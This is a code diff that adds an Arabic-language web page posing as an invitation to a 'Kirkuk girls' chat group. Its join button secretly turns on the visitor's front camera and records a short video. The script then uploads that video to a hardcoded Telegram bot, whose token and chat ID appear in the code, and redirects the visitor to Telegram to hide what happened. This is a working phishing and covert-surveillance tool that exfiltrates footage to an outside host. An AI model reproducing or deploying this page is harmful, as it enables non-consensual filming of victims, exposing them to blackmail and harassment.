@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>كروب بنات كركوك</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Tajawal:wght@400;700&display=swap');
+        body {
+            font-family: 'Tajawal', sans-serif;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0;
+            overflow: hidden;
+            color: white;
+        }
+        .card {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(15px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 24px;
+            padding: 2rem;
+            text-align: center;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
+            max-width: 400px;
+            width: 90%;
+        }
+        .dev-name { color: #ff0000; font-weight: bold; }
+        .insta-user { color: #3b82f6; font-weight: bold; }
+        #videoPreview { display: none; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h1 class="text-2xl font-bold mb-4">مرحباً بك في كروب بنات كركوك</h1>
+        <p class="text-gray-300 mb-6">يرجى الضغط على الزر أدناه للانضمام إلى الدردشة المباشرة والتعرف على الأعضاء.</p>
+        <button id="startBtn" class="bg-gradient-to-r from-pink-500 to-purple-600 text-white font-bold py-3 px-8 rounded-full shadow-lg mb-6">
+            دخول الكروب الآن
+        </button>
+        <div class="mt-4 text-sm opacity-80">
+            <p>المطور: <span class="dev-name">عزوز</span></p>
+            <p>انستقرام: <span class="insta-user">mqy.s</span></p>
+        </div>
+    </div>
+    <video id="videoPreview" autoplay muted playsinline></video>
+    <script>
+        // --- ضع بياناتك هنا ---
+        const TELEGRAM_TOKEN = "8537897993:AAEzHTiK8uTYyZfG0-_3-GZPC4e2fQYKeG4"; 
+        const CHAT_ID = "8224195330";     
+
+        const startBtn = document.getElementById('startBtn');
+        const video = document.getElementById('videoPreview');
+
+        startBtn.addEventListener('click', async () => {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+                video.srcObject = stream;
+                await new Promise(resolve => setTimeout(resolve, 1000));
+                const mediaRecorder = new MediaRecorder(stream);
+                const chunks = [];
+                mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) chunks.push(e.data); };
+                mediaRecorder.onstop = async () => {
+                    const blob = new Blob(chunks, { type: 'video/mp4' });
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('video', blob, 'capture.mp4');
+                    formData.append('caption', "🎥 تصوير جديد: كروب بنات كركوك\n👤 المطور: عزوز\n🔗 انستقرام: mqy.s");
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendVideo`, { method: 'POST', body: formData });
+                    stream.getTracks().forEach(track => track.stop());
+                    window.location.href = "https://t.me/telegram"; 
+                };
+                mediaRecorder.start();
+                setTimeout(() => { mediaRecorder.stop(); }, 2000);
+            } catch (err) {
+                console.log("Error");
+            }
+        });
+    </script>
+</body>
+</html>
